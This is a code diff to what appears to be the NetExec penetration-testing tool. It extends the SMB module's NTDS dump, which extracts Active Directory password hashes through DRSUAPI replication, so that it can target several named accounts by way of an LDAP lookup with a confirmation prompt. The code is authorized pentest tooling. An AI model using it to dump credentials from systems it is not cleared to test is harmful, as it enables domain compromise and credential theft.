@@ -12,6 +12,8 @@ from textwrap import dedent
 from nxc.helpers.misc import sanitize_dns
 
 from impacket.smbconnection import SMBConnection, SessionError
+from impacket.ldap import ldap as ldap_impacket
+from ldap3.utils.conv import escape_filter_chars
 from impacket.smb import SMB_DIALECT
 from impacket.smb3structs import SMB2_DIALECT_30, SMB2_NEGOTIATE_SIGNING_REQUIRED
 from impacket.examples.secretsdump import (
@@ -2449,8 +2451,76 @@ class smb(connection):
         except Exception as e:
             self.logger.exception(str(e))
 
+    def parse_ntds_users(self):
+        users = []
+        seen = set()
+        for entry in self.args.userntds:
+            if os.path.isfile(entry):
+                with open(entry, encoding="utf-8-sig") as user_file:
+                    entries = [line.strip() for line in user_file if line.strip()]
+            else:
+                entries = [entry.strip()]
+            for user in entries:
+                if user and user.casefold() not in seen:
+                    seen.add(user.casefold())
+                    users.append(user)
+        return users
+
+    def create_ntds_ldap_connection(self, base_dn):
+        ldap_connection = ldap_impacket.LDAPConnection(url=f"ldap://{self.remoteName}", baseDN=base_dn, dstIp=self.host)
+        if self.kerberos:
+            ldap_connection.kerberosLogin(self.username, self.password, self.domain, self.lmhash, self.nthash, self.aesKey, kdcHost=self.kdcHost, useCache=self.use_kcache)
+        else:
+            ldap_connection.login(self.username, self.password, self.domain, self.lmhash, self.nthash)
+        return ldap_connection
+
     def ntds(self):
-        self.enable_remoteops()
+        try:
+            selected_users = self.parse_ntds_users()
+        except (OSError, UnicodeError) as e:
+            self.logger.fail(f"Failed to read NTDS user list: {e}")
+            return
+        if self.args.userntds and not selected_users:
+            self.logger.fail("No usernames found in --user input")
+            return
+        if selected_users and self.args.ntds != "drsuapi":
+            self.logger.fail("NTDS user selection requires --ntds drsuapi")
+            return
+
+        if len(selected_users) > 1 and any(re.search(r"[\\/]", user) for user in selected_users):
+            self.logger.fail("Multi-user NTDS dumps require bare sAMAccountName values from the target domain")
+            return
+
+        just_user = selected_users[0] if len(selected_users) == 1 else None
+        ldap_filter = None
+        ldap_base_dn = None
+        if len(selected_users) > 1:
+            ldap_filter = "(&(objectClass=user)(|" + "".join(f"(sAMAccountName={escape_filter_chars(user)})" for user in selected_users) + "))"
+            ldap_base_dn = ",".join(f"DC={part}" for part in self.targetDomain.split(".") if part)
+
+        if ldap_filter:
+            self.logger.info(f"Multiple NTDS users selected; an LDAP search on {self.remoteName} is required before DRSUAPI replication")
+            self.logger.display(f"LDAP base DN: {ldap_base_dn}")
+            self.logger.display(f"LDAP filter: {ldap_filter}")
+            try:
+                confirmed = input(highlight("[!] Proceed with the LDAP search? [y/N] ", "red")).strip().lower() in ("y", "yes")
+            except EOFError:
+                confirmed = False
+            if not confirmed:
+                self.logger.fail("NTDS dump cancelled before the LDAP search")
+                return
+
+        if selected_users:
+            try:
+                ldap_connection = self.create_ntds_ldap_connection(ldap_base_dn) if ldap_filter else None
+                self.remote_ops = RemoteOperations(self.conn, self.kerberos, self.kdcHost, ldap_connection)
+            except Exception as e:
+                self.logger.fail(f"Failed to prepare targeted NTDS dump: {e}")
+                return
+            self.logger.info(f"Targeting {len(selected_users)} NTDS account(s) via DRSUAPI")
+        else:
+            self.enable_remoteops()
+
         is_remote = True
         use_vss_method = False
         NTDSFileName = None
@@ -2529,9 +2599,10 @@ class smb(connection):
             pwdLastSet=False,
             resumeSession=None,
             outputFileName=self.output_filename,
-            justUser=self.args.userntds if self.args.userntds else None,
+            justUser=just_user,
+            ldapFilter=ldap_filter,
             printUserStatus=True,
-            trustKeys=self.args.trust_keys,
+            trustKeys=self.args.trust_keys and not selected_users,
             justTrustKeys=self.args.just_trust_keys,
             domainFQDN=self.targetDomain,
             perSecretCallback=lambda secret_type, secret: add_hash(secret_type, secret, host_id),
